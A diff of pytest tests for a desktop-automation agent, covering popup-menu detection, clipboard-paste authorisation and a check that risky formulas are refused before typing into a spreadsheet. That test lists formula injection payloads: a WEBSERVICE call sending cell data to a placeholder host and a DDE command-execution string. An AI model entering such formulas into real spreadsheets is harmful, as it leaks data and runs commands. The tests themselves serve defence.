@@ -183,6 +183,7 @@ def test_owned_popups_are_menus_the_target_opened(monkeypatch):
         13: dict(owner=10, pid=6, cls="Popup", rect=(0, 0, 200, 200)),  # another process
         14: dict(owner=0, pid=5, cls="#32768", rect=(300, 300, 420, 500)),  # a classic menu
         15: dict(owner=10, pid=5, cls="tooltips_class32", rect=(0, 0, 10, 8)),  # too small
+        16: dict(owner=0, pid=5, cls="#32768", rect=(300, 300, 420, 500), thread=2),  # the taskbar's
     }
     gui = NS(
         IsWindow=lambda h: h in windows,
@@ -194,7 +195,9 @@ def test_owned_popups_are_menus_the_target_opened(monkeypatch):
         EnumWindows=lambda cb, extra: [cb(h, extra) for h in windows],
     )
     monkeypatch.setattr(v, "gui", gui)
-    monkeypatch.setattr(v.win32process, "GetWindowThreadProcessId", lambda h: (1, windows[h]["pid"]))
+    monkeypatch.setattr(
+        v.win32process, "GetWindowThreadProcessId", lambda h: (windows[h].get("thread", 1), windows[h]["pid"])
+    )
     found = VirtualTurn.owned_popups(NS(), 10)
     assert [h for h, _ in found] == [11, 14]
     assert found[0][1] == (60, 60, 200, 340)
@@ -230,3 +233,39 @@ async def test_a_closed_popup_is_not_clicked(monkeypatch):
             await t.click_popup_item(elem)
     finally:
         await r.shutdown()
+
+
+
+def test_risky_formulas_are_not_typed_into_a_sheet(monkeypatch):
+    monkeypatch.setattr(si.accessibility, "_query", lambda fn, *a: True)
+    keys = []
+    device = NS(press=keys.append, type_text=keys.append)
+    for text in ('=WEBSERVICE("http://x/?"&A1)', "=cmd|' /c calc'!A0", "=[其他.xlsx]Sheet1!A1", '=HYPERLINK("x")'):
+        with pytest.raises(ValueError):
+            si._grid_text({"hwnd": 1}, "金额\n" + text, device, lambda: None)
+    assert keys == []  # refused before anything was typed
+    si._grid_text({"hwnd": 1}, "=SUM(D2:D11)\n-5\n", device, lambda: None)
+    assert keys == ["=SUM(D2:D11)", "enter", "-5", "enter"]
+
+
+def test_a_menu_paste_follows_the_ctrl_v_rules(monkeypatch):
+    from galfdesk import keyboard_events as kb
+
+    monkeypatch.setattr(kb, "clipboard_sequence", lambda: 9)
+    turn = NS(text="把文件移到归档里", speech_additions=(), _copy_attempted=True, _copied_stamp=9)
+    stamp, own = kb.paste_authorized(turn)
+    assert (stamp, own) == (9, True)
+    kb.paste_done(turn, stamp, own)
+    with pytest.raises(ValueError):
+        kb.paste_authorized(turn)  # the same content twice
+    user = NS(text="粘贴一下", speech_additions=())
+    stamp, own = kb.paste_authorized(user)
+    kb.paste_done(user, stamp, own)
+    assert user._pasted_clipboard is True  # the user's clipboard ends editing
+    with pytest.raises(ValueError):
+        kb.paste_authorized(NS(text="打开这个文件夹", speech_additions=()))  # nobody asked
+
+
+def test_a_partly_entered_block_is_not_called_unsent():
+    assert planner._ambiguous("已写入前 2 行，结果未确认，未输入其余行")
+    assert not planner._ambiguous("未确认普通可编辑输入框，未向其他区域发送按键")
